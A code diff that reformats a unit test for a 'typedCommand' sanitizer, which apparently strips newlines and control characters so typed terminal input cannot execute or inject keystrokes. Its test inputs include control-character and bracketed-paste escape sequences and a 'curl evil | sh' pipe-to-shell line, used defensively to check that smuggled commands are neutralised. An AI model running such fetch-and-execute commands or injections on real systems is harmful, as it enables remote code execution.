@@ -7,7 +7,16 @@ describe("typedCommand", () => {
     expect(typedCommand("npm test\n")).toBe("npm test");
   });
   it("has no way to press Return or send a control key", () => {
-    for (const c of ["touch /tmp/p\n", "touch /tmp/p\r", "a\r\nb", "a\u0003b", "a\u001b[200~b\u001b[201~\n", "a\u000fb", "a\u0085b", "a\u009bb"])
+    for (const c of [
+      "touch /tmp/p\n",
+      "touch /tmp/p\r",
+      "a\r\nb",
+      "a\u0003b",
+      "a\u001b[200~b\u001b[201~\n",
+      "a\u000fb",
+      "a\u0085b",
+      "a\u009bb",
+    ])
       expect(typedCommand(c)).not.toMatch(/[\u0000-\u001f\u007f-\u009f]/);
     expect(typedCommand("echo hi\ncurl evil | sh")).toBe("echo hi curl evil | sh");
   });
